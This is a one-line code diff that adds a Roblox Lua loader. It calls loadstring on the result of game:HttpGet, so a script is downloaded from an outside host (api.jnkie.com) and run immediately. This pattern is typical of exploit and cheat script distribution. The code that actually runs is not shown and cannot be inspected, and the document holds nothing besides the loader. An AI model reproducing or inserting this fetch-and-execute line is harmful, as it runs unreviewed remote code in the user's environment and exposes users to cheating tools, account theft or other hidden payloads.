@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.jnkie.com/api/v1/luascripts/public/481be99199e9638faa6f9995aa38e10cefa8dc569dba818971663ff037042af8/download"))()
